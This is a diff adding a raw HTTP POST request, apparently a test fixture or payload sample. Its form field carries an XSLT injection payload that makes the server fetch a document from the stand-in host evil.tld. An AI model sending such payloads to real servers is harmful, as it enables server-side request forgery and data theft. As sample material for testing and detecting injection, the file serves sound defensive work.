@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 103
+Connection: close
+
+file="<xsl:template match="/"><xsl:copy-of select="document('http://evil.tld/x.xml')"/></xsl:template>"
